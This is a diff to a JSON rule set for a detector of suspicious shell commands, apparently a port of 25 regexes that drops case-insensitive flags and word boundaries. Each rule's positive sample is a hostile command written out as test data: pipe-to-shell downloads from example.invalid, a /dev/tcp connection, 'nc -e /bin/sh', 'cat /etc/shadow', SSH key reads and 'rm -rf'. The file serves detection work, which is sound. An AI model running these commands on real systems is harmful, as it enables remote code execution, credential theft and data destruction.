@@ -2,175 +2,175 @@
   {
     "id": "R01",
     "name": "encoded-powershell",
-    "pattern": "(?i)powershell(?:\\.exe)?.*-(?:enc|encodedcommand)\\s+[A-Za-z0-9+/=]{20,}",
+    "pattern": "[pP][oO][wW][eE][rR][sS][hH][eE][lL][lL](?:[.][eE][xX][eE])?[ -~]*-(?:[eE][nN][cC]|[eE][nN][cC][oO][dD][eE][dD][cC][oO][mM][mM][aA][nN][dD])[ ]+[A-Za-z0-9+/=]{20,}",
     "positive": "powershell.exe -enc AAAAAAAAAAAAAAAAAAAAAAAA",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R02",
     "name": "curl-pipe-shell",
-    "pattern": "(?i)curl\\s+.*\\|\\s*(?:ba)?sh",
+    "pattern": "[cC][uU][rR][lL][ ]+[ -~]*[|][ ]*(?:[bB][aA])?[sS][hH]",
     "positive": "curl https://example.invalid/a | bash",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R03",
     "name": "wget-pipe-shell",
-    "pattern": "(?i)wget\\s+.*\\|\\s*(?:ba)?sh",
+    "pattern": "[wW][gG][eE][tT][ ]+[ -~]*[|][ ]*(?:[bB][aA])?[sS][hH]",
     "positive": "wget -qO- https://example.invalid/a | sh",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R04",
     "name": "hidden-powershell",
-    "pattern": "(?i)powershell.*-(?:w|windowstyle)\\s+hidden",
+    "pattern": "[pP][oO][wW][eE][rR][sS][hH][eE][lL][lL][ -~]*-(?:[wW]|[wW][iI][nN][dD][oO][wW][sS][tT][yY][lL][eE])[ ]+[hH][iI][dD][dD][eE][nN]",
     "positive": "powershell -windowstyle hidden",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R05",
     "name": "powershell-download",
-    "pattern": "(?i)powershell.*(?:downloadstring|downloadfile)",
+    "pattern": "[pP][oO][wW][eE][rR][sS][hH][eE][lL][lL][ -~]*(?:[dD][oO][wW][nN][lL][oO][aA][dD][sS][tT][rR][iI][nN][gG]|[dD][oO][wW][nN][lL][oO][aA][dD][fF][iI][lL][eE])",
     "positive": "powershell DownloadString",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R06",
     "name": "powershell-iex",
-    "pattern": "(?i)powershell.*(?:invoke-expression|\\biex\\b)",
+    "pattern": "[pP][oO][wW][eE][rR][sS][hH][eE][lL][lL][ -~]*(?:[iI][nN][vV][oO][kK][eE]-[eE][xX][pP][rR][eE][sS][sS][iI][oO][nN]|[iI][eE][xX])",
     "positive": "powershell Invoke-Expression",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R07",
     "name": "cmd-powershell",
-    "pattern": "(?i)cmd(?:\\.exe)?\\s+/c\\s+.*powershell",
+    "pattern": "[cC][mM][dD](?:[.][eE][xX][eE])?[ ]+/[cC][ ]+[ -~]*[pP][oO][wW][eE][rR][sS][hH][eE][lL][lL]",
     "positive": "cmd.exe /c powershell.exe",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R08",
     "name": "python-base64",
-    "pattern": "(?i)python.*-c\\s+.*(?:b64decode|base64)",
+    "pattern": "[pP][yY][tT][hH][oO][nN][ -~]*-[cC][ ]+[ -~]*(?:[bB]64[dD][eE][cC][oO][dD][eE]|[bB][aA][sS][eE]64)",
     "positive": "python -c base64.b64decode",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R09",
     "name": "shell-tcp",
-    "pattern": "(?i)(?:bash|sh).*[/]dev[/]tcp[/]",
+    "pattern": "(?:[bB][aA][sS][hH]|[sS][hH])[ -~]*[/][dD][eE][vV][/][tT][cC][pP][/]",
     "positive": "bash -c /dev/tcp/example.invalid/443",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R10",
     "name": "netcat-shell",
-    "pattern": "(?i)\\b(?:nc|ncat|netcat)\\b.*\\s-e\\s+.*(?:sh|cmd)",
+    "pattern": "(?:[nN][cC]|[nN][cC][aA][tT]|[nN][eE][tT][cC][aA][tT])[ -~]*[ ]-[eE][ ]+[ -~]*(?:[sS][hH]|[cC][mM][dD])",
     "positive": "nc -e /bin/sh",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R11",
     "name": "add-user",
-    "pattern": "(?i)\\bnet\\s+user\\b.*\\s/add\\b",
+    "pattern": "[nN][eE][tT][ ]+[uU][sS][eE][rR][ -~]*[ ]/[aA][dD][dD]",
     "positive": "net user example /add",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R12",
     "name": "create-service",
-    "pattern": "(?i)\\bsc(?:\\.exe)?\\s+create\\b",
+    "pattern": "[sS][cC](?:[.][eE][xX][eE])?[ ]+[cC][rR][eE][aA][tT][eE]",
     "positive": "sc.exe create example",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R13",
     "name": "schedule-task",
-    "pattern": "(?i)schtasks(?:\\.exe)?.*/create\\b",
+    "pattern": "[sS][cC][hH][tT][aA][sS][kK][sS](?:[.][eE][xX][eE])?[ -~]*/[cC][rR][eE][aA][tT][eE]",
     "positive": "schtasks.exe /create /tn example",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R14",
     "name": "registry-run",
-    "pattern": "(?i)\\breg(?:\\.exe)?\\s+add\\b.*(?:runonce|currentversion\\\\run)",
+    "pattern": "[rR][eE][gG](?:[.][eE][xX][eE])?[ ]+[aA][dD][dD][ -~]*(?:[rR][uU][nN][oO][nN][cC][eE]|[cC][uU][rR][rR][eE][nN][tT][vV][eE][rR][sS][iI][oO][nN]\\\\[rR][uU][nN])",
     "positive": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R15",
     "name": "rundll-script",
-    "pattern": "(?i)rundll32.*(?:javascript:|vbscript:)",
+    "pattern": "[rR][uU][nN][dD][lL][lL]32[ -~]*(?:[jJ][aA][vV][aA][sS][cC][rR][iI][pP][tT]:|[vV][bB][sS][cC][rR][iI][pP][tT]:)",
     "positive": "rundll32 javascript:example",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R16",
     "name": "mshta-remote",
-    "pattern": "(?i)mshta(?:\\.exe)?\\s+https?://",
+    "pattern": "[mM][sS][hH][tT][aA](?:[.][eE][xX][eE])?[ ]+[hH][tT][tT][pP][sS]?://",
     "positive": "mshta.exe https://example.invalid/a",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R17",
     "name": "certutil-download",
-    "pattern": "(?i)certutil.*-(?:urlcache|split)\\b",
+    "pattern": "[cC][eE][rR][tT][uU][tT][iI][lL][ -~]*-(?:[uU][rR][lL][cC][aA][cC][hH][eE]|[sS][pP][lL][iI][tT])",
     "positive": "certutil -urlcache https://example.invalid/a",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R18",
     "name": "bits-transfer",
-    "pattern": "(?i)bitsadmin.*/transfer\\b",
+    "pattern": "[bB][iI][tT][sS][aA][dD][mM][iI][nN][ -~]*/[tT][rR][aA][nN][sS][fF][eE][rR]",
     "positive": "bitsadmin /transfer example",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R19",
     "name": "download-temp",
-    "pattern": "(?i)(?:curl|wget).*\\s(?:-o|--output)\\s+/tmp/",
+    "pattern": "(?:[cC][uU][rR][lL]|[wW][gG][eE][tT])[ -~]*[ ](?:-[oO]|--[oO][uU][tT][pP][uU][tT])[ ]+/[tT][mM][pP]/",
     "positive": "curl --output /tmp/example",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R20",
     "name": "chmod-temp",
-    "pattern": "(?i)chmod\\s+\\+x\\s+/tmp/",
+    "pattern": "[cC][hH][mM][oO][dD][ ]+[+][xX][ ]+/[tT][mM][pP]/",
     "positive": "chmod +x /tmp/example",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R21",
     "name": "useradd",
-    "pattern": "(?i)\\b(?:sudo\\s+)?useradd\\s+",
+    "pattern": "(?:[sS][uU][dD][oO][ ]+)?[uU][sS][eE][rR][aA][dD][dD][ ]+",
     "positive": "sudo useradd example",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R22",
     "name": "remove-recursive",
-    "pattern": "(?i)\\brm\\s+-[a-z]*r[a-z]*f\\s+/",
+    "pattern": "[rR][mM][ ]+-[a-zA-Z]*[rR][a-zA-Z]*[fF][ ]+/",
     "positive": "rm -rf /example",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R23",
     "name": "shadow-access",
-    "pattern": "(?i)\\b(?:cat|cp|tar)\\b.*[/]etc[/]shadow",
+    "pattern": "(?:[cC][aA][tT]|[cC][pP]|[tT][aA][rR])[ -~]*[/][eE][tT][cC][/][sS][hH][aA][dD][oO][wW]",
     "positive": "cat /etc/shadow",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R24",
     "name": "ssh-key-access",
-    "pattern": "(?i)\\b(?:cat|cp|tar)\\b.*\\.ssh[/](?:id_rsa|id_ed25519)",
+    "pattern": "(?:[cC][aA][tT]|[cC][pP]|[tT][aA][rR])[ -~]*[.][sS][sS][hH][/](?:[iI][dD]_[rR][sS][aA]|[iI][dD]_[eE][dD]25519)",
     "positive": "cat /example/.ssh/id_rsa",
     "negative": "notepad.exe notes.txt"
   },
   {
     "id": "R25",
     "name": "archive-temp",
-    "pattern": "(?i)\\btar\\s+.*(?:-c|--create).*[/]tmp[/]",
+    "pattern": "[tT][aA][rR][ ]+[ -~]*(?:-[cC]|--[cC][rR][eE][aA][tT][eE])[ -~]*[/][tT][mM][pP]/",
     "positive": "tar -czf /tmp/example.tar /example",
     "negative": "notepad.exe notes.txt"
   }
